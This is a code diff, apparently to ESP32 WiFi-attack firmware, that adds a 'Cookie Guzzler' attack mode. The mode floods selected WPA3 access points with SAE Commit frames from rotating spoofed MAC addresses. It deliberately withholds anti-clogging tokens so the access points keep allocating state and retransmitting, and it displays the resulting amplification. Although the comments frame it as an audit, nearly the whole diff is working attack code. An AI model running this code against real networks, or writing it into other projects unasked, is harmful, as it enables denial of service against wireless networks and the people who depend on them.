@@ -10,6 +10,7 @@
 #include "ReconMission.h"
 #include "FoxHuntTarget.h"
 #include "BlerpCheck.h"
+#include "CookieGuzzler.h"
 #include "BeaconFrame.h"
 #include "WdgResponse.h"
 #include "UploadStreamBuffer.h"
@@ -2780,7 +2781,8 @@ void WiFiScan::StartScan(uint8_t scan_mode, uint16_t color) {
 
   if (scan_mode == WIFI_SCAN_PROBE)
     RunProbeScan(scan_mode, color);
-  else if ((scan_mode == WIFI_SCAN_SAE_COMMIT) || (scan_mode == WIFI_ATTACK_SAE_COMMIT))
+  else if ((scan_mode == WIFI_SCAN_SAE_COMMIT) || (scan_mode == WIFI_ATTACK_SAE_COMMIT) ||
+           (scan_mode == WIFI_ATTACK_COOKIE_GUZZLER))
     RunSAEScan(scan_mode, color);
   else if (scan_mode == WIFI_SCAN_DETECT_FOLLOW) {
     #ifdef HAS_BT
@@ -3225,6 +3227,7 @@ void WiFiScan::StopScan(uint8_t scan_mode) {
   (currentScanMode == WIFI_ATTACK_SLEEP) ||
   (currentScanMode == WIFI_ATTACK_SLEEP_TARGETED) ||
   (currentScanMode == WIFI_ATTACK_SAE_COMMIT) ||
+  (currentScanMode == WIFI_ATTACK_COOKIE_GUZZLER) ||
   (currentScanMode == WIFI_ATTACK_MIMIC) ||
   (currentScanMode == WIFI_ATTACK_RICK_ROLL) ||
   (currentScanMode == WIFI_ATTACK_FUNNY_BEACON) ||
@@ -6989,9 +6992,10 @@ void WiFiScan::RunDeauthScan(uint8_t scan_mode, uint16_t color) {
 }
 
 void WiFiScan::RunSAEScan(uint8_t scan_mode, uint16_t color) {
+  const bool is_guzzler = (scan_mode == WIFI_ATTACK_COOKIE_GUZZLER);
   if (scan_mode == WIFI_SCAN_SAE_COMMIT)
     this->startPcap("sae_commit");
-  else if (scan_mode != WIFI_ATTACK_SAE_COMMIT)
+  else if ((scan_mode != WIFI_ATTACK_SAE_COMMIT) && !is_guzzler)
     return;
 
   this->setLEDMode(MODE_SNIFF);
@@ -7000,15 +7004,32 @@ void WiFiScan::RunSAEScan(uint8_t scan_mode, uint16_t color) {
     this->setupScanDisplayArea(TFT_BLACK, color);
     #ifdef HAS_FULL_SCREEN
       display_obj.tft.fillRect(0,16,SCREEN_WIDTH,16, color);
-      display_obj.tft.drawCentreString(F("SAE Commit"),SCREEN_WIDTH / 2,16,2);
+      display_obj.tft.drawCentreString(is_guzzler ? F("Cookie Guzzler") : F("SAE Commit"),SCREEN_WIDTH / 2,16,2);
     #endif
     this->prepareScanStage(TFT_GREEN, TFT_BLACK);
   #endif
 
-  if (scan_mode == WIFI_ATTACK_SAE_COMMIT)
+  if ((scan_mode == WIFI_ATTACK_SAE_COMMIT) || is_guzzler)
     this->initMbedtls();
 
-  if (scan_mode != WIFI_ATTACK_SAE_COMMIT)
+  if (is_guzzler) {
+    // Fresh audit: zero per-target metrics and global SAE counters
+    extern LinkedList<AccessPoint>* access_points;
+    for (int i = 0; i < access_points->size(); i++) {
+      AccessPoint ap = access_points->get(i);
+      ap.guz_tx = 0;
+      ap.guz_rx = 0;
+      ap.guz_burst = 0;
+      ap.guz_last_ms = 0;
+      memset(ap.guz_src, 0, sizeof(ap.guz_src));
+      access_points->set(i, ap);
+    }
+    this->data_frames = 0;
+    this->mgmt_frames = 0;
+    this->guz_last_serial_ms = 0;
+  }
+
+  if ((scan_mode != WIFI_ATTACK_SAE_COMMIT) && !is_guzzler)
     esp_wifi_init(&cfg2);
   else
     esp_wifi_init(&cfg);
@@ -7016,7 +7037,7 @@ void WiFiScan::RunSAEScan(uint8_t scan_mode, uint16_t color) {
     esp_wifi_set_country(&country);
     esp_event_loop_create_default();
   #endif
-  if (scan_mode != WIFI_ATTACK_SAE_COMMIT)
+  if ((scan_mode != WIFI_ATTACK_SAE_COMMIT) && !is_guzzler)
     this->setWiFiMode(WIFI_MODE_NULL, beaconSnifferCallback);
   else
     this->setWiFiMode(WIFI_MODE_STA, beaconSnifferCallback);
@@ -8784,6 +8805,153 @@ void WiFiScan::saeAttackLoop(uint32_t currentTime) {
   #endif
 }
 
+// Cookie Guzzler (SAE muted-peer audit): per-target bursts of valid SAE
+// Commits from one spoofed MAC at a time, never answering. Vulnerable APs
+// retransmit their Commit/cookie frames; the on-screen amplification factor
+// (RX/TX) is the finding.
+void WiFiScan::guzzlerAttackLoop(uint32_t currentTime) {
+  extern LinkedList<AccessPoint>* access_points;
+
+  bool any_selected = false;
+  for (int i = 0; i < access_points->size(); i++) { // Find selected APs
+    AccessPoint access_point = access_points->get(i);
+    if (!access_point.selected) continue;
+    any_selected = true;
+
+    if (this->set_channel != access_point.channel) // Set channel to AP's channel
+      this->changeChannel(access_point.channel);
+
+    if (currentTime - access_point.guz_last_ms >= CookieGuzzler::BURST_INTERVAL_MS) {
+      bool mac_unset = true;
+      for (int b = 0; b < 6; b++)
+        if (access_point.guz_src[b]) { mac_unset = false; break; }
+
+      // Rotate to a fresh spoofed MAC once the burst budget is spent, so the
+      // AP keeps building new SAE instances instead of completing old ones.
+      if (mac_unset || CookieGuzzler::burst_exhausted(access_point.guz_burst,
+                                                      CookieGuzzler::DEFAULT_BURST_LEN)) {
+        generateRandomMac(access_point.guz_src);
+        access_point.guz_burst = 0;
+      }
+
+      // Muted peer: never echo the anti-clogging token back (include_act = false)
+      if (this->sendSAECommitFrame(access_point.bssid, access_point.guz_src, false))
+        access_point.guz_tx++;
+
+      access_point.guz_burst++;
+      access_point.guz_last_ms = currentTime;
+      access_points->set(i, access_point);
+    }
+  }
+
+  // Serial audit log: one line per target per second
+  if (currentTime - this->guz_last_serial_ms >= CookieGuzzler::UI_INTERVAL_MS) {
+    this->guz_last_serial_ms = currentTime;
+    for (int i = 0; i < access_points->size(); i++) {
+      const AccessPoint access_point = access_points->get(i);
+      if (!access_point.selected) continue;
+      char stats[48];
+      CookieGuzzler::format_stats(stats, sizeof(stats), access_point.guz_tx, access_point.guz_rx);
+      const char* level = "LOW";
+      switch (CookieGuzzler::amp_level(CookieGuzzler::amplification(access_point.guz_tx, access_point.guz_rx))) {
+        case CookieGuzzler::AMP_MID:  level = "MID";  break;
+        case CookieGuzzler::AMP_HIGH: level = "HIGH"; break;
+        default: break;
+      }
+      Serial.println("GUZZLER " + access_point.essid + " " + String(stats) + " " + level);
+    }
+  }
+
+  #ifdef HAS_SCREEN
+    if (currentTime - this->last_ui_update >= CookieGuzzler::UI_INTERVAL_MS) {
+      this->last_ui_update = millis();
+
+      display_obj.tft.fillRect(0,
+                              (STATUS_BAR_WIDTH * 2) + 1 + EXT_BUTTON_WIDTH,
+                              TFT_WIDTH,
+                              TFT_HEIGHT - STATUS_BAR_WIDTH + 1,
+                              TFT_BLACK);
+
+      #ifndef HAS_MINI_SCREEN
+        display_obj.tft.setCursor(0, (STATUS_BAR_WIDTH * 3) + CHAR_WIDTH + EXT_BUTTON_WIDTH);
+        display_obj.tft.setTextSize(2);
+      #else
+        display_obj.tft.setCursor(0, (STATUS_BAR_WIDTH * 2) + CHAR_WIDTH + EXT_BUTTON_WIDTH);
+        display_obj.tft.setTextSize(1);
+      #endif
+
+      if (!any_selected) {
+        display_obj.tft.setTextColor(TFT_ORANGE, TFT_BLACK);
+        display_obj.tft.println(F("No targets selected"));
+        return;
+      }
+
+      char stats[48];
+      uint32_t total_tx = 0;
+      uint32_t total_rx = 0;
+      uint8_t shown = 0;
+      uint8_t hidden = 0;
+      // Two text rows per target; cap so the panel never scrolls off
+      const uint8_t max_targets =
+        #ifndef HAS_MINI_SCREEN
+          6;
+        #else
+          10;
+        #endif
+
+      for (int i = 0; i < access_points->size(); i++) {
+        const AccessPoint access_point = access_points->get(i);
+        if (!access_point.selected) continue;
+
+        total_tx += access_point.guz_tx;
+        total_rx += access_point.guz_rx;
+
+        if (shown >= max_targets) { hidden++; continue; }
+
+        String name = access_point.essid.length() ? access_point.essid : macToString(access_point.bssid);
+        name = name.substring(0, 14);
+        display_obj.tft.setTextColor(TFT_CYAN, TFT_BLACK);
+        display_obj.tft.println(name);
+
+        CookieGuzzler::format_stats(stats, sizeof(stats), access_point.guz_tx, access_point.guz_rx);
+        const CookieGuzzler::AmpLevel level =
+            CookieGuzzler::amp_level(CookieGuzzler::amplification(access_point.guz_tx, access_point.guz_rx));
+        uint16_t amp_color = TFT_WHITE;
+        if (level == CookieGuzzler::AMP_MID) amp_color = TFT_ORANGE;
+        else if (level == CookieGuzzler::AMP_HIGH) amp_color = TFT_RED;
+
+        #ifndef HAS_MINI_SCREEN
+          display_obj.tft.setTextSize(1);
+        #endif
+        display_obj.tft.setTextColor(amp_color, TFT_BLACK);
+        display_obj.tft.println(String(stats));
+        #ifndef HAS_MINI_SCREEN
+          display_obj.tft.setTextSize(2);
+        #endif
+        shown++;
+      }
+
+      if (hidden > 0) {
+        #ifndef HAS_MINI_SCREEN
+          display_obj.tft.setTextSize(1);
+        #endif
+        display_obj.tft.setTextColor(TFT_SILVER, TFT_BLACK);
+        display_obj.tft.println("+" + (String)hidden + " more");
+        #ifndef HAS_MINI_SCREEN
+          display_obj.tft.setTextSize(2);
+        #endif
+      }
+
+      CookieGuzzler::format_stats(stats, sizeof(stats), total_tx, total_rx);
+      #ifndef HAS_MINI_SCREEN
+        display_obj.tft.setTextSize(1);
+      #endif
+      display_obj.tft.setTextColor(TFT_GREEN, TFT_BLACK);
+      display_obj.tft.println("TOTAL " + (String)stats);
+    }
+  #endif
+}
+
 inline uint16_t WiFiScan::le16(const uint8_t *p) {
   return (uint16_t)p[0] | ((uint16_t)p[1] << 8);
 }
@@ -8829,7 +8997,7 @@ bool WiFiScan::initMbedtls() {
   return true;
 }
 
-bool WiFiScan::sendSAECommitFrame(uint8_t* targ_addr, uint8_t* src_addr) {
+bool WiFiScan::sendSAECommitFrame(uint8_t* targ_addr, uint8_t* src_addr, bool include_act) {
   uint8_t frame[256];
   uint8_t ecp_point_bin[65];
   size_t bin_len = 0;
@@ -8878,7 +9046,7 @@ bool WiFiScan::sendSAECommitFrame(uint8_t* targ_addr, uint8_t* src_addr) {
     current_index++;
 
   // If ACT exists, append it to the frame
-  if (this->current_act_len > 0 && current_act != NULL) {
+  if (include_act && this->current_act_len > 0 && current_act != NULL) {
     *current_index++ = 0x4C; // ACT required
 
     *current_index++ = this->current_act_len;
@@ -8932,7 +9100,10 @@ bool WiFiScan::getSAEACT(const uint8_t *frame, size_t frame_len, uint16_t &group
     }
 
     // Filter on ACT required
-    if (frame[28] == 0x4C) {
+    // Muted-peer (Cookie Guzzler) mode must never echo a token back: the
+    // unanswered cookie is what drives the retransmissions we measure.
+    if (frame[28] == 0x4C &&
+        wifi_scan_obj.currentScanMode != WIFI_ATTACK_COOKIE_GUZZLER) {
 
       const uint8_t *act_index = frame + frame_header_len;
       act_len_out = frame_len - frame_header_len;
@@ -9299,7 +9470,8 @@ void WiFiScan::beaconSnifferCallback(void* buf, wifi_promiscuous_pkt_type_t type
     }
   }
   else if ((wifi_scan_obj.currentScanMode == WIFI_SCAN_SAE_COMMIT) ||
-           (wifi_scan_obj.currentScanMode == WIFI_ATTACK_SAE_COMMIT)) {
+           (wifi_scan_obj.currentScanMode == WIFI_ATTACK_SAE_COMMIT) ||
+           (wifi_scan_obj.currentScanMode == WIFI_ATTACK_COOKIE_GUZZLER)) {
     if (type == WIFI_PKT_MGMT) {
       uint16_t group = 0;
       size_t act_len = 0;
@@ -9310,7 +9482,23 @@ void WiFiScan::beaconSnifferCallback(void* buf, wifi_promiscuous_pkt_type_t type
 
       if (wifi_scan_obj.getSAEACT(snifferPacket->payload, len, group, act_len)) {
         wifi_scan_obj.mgmt_frames++;
-        if (wifi_scan_obj.currentScanMode != WIFI_ATTACK_SAE_COMMIT) {
+        if (wifi_scan_obj.currentScanMode == WIFI_ATTACK_COOKIE_GUZZLER) {
+          // Attribute every SAE frame transmitted BY a targeted AP
+          // (addr2 == bssid for AP-originated frames) to that AP's audit
+          // counter. Frames from real stations (addr2 = client MAC) do not
+          // match and are correctly ignored.
+          extern LinkedList<AccessPoint>* access_points;
+          for (int i = 0; i < access_points->size(); i++) {
+            AccessPoint ap = access_points->get(i);
+            if (ap.selected && wifi_scan_obj.mac_cmp(src_addr, ap.bssid)) {
+              ap.guz_rx++;
+              access_points->set(i, ap);
+              break;
+            }
+          }
+        }
+        if ((wifi_scan_obj.currentScanMode != WIFI_ATTACK_SAE_COMMIT) &&
+            (wifi_scan_obj.currentScanMode != WIFI_ATTACK_COOKIE_GUZZLER)) {
           #ifdef HAS_SCREEN
             display_string.concat(WHITE_KEY);
             display_string.concat((String)snifferPacket->rx_ctrl.rssi);
@@ -13183,6 +13371,9 @@ void WiFiScan::main(uint32_t currentTime)
   }
   else if (currentScanMode == WIFI_ATTACK_SAE_COMMIT) {
     this->saeAttackLoop(currentTime);
+  }
+  else if (currentScanMode == WIFI_ATTACK_COOKIE_GUZZLER) {
+    this->guzzlerAttackLoop(currentTime);
   }
   else if (currentScanMode == WIFI_ATTACK_DEAUTH) {
     uint8_t broadcast_mac[6] = {0xff, 0xff, 0xff, 0xff, 0xff, 0xff};
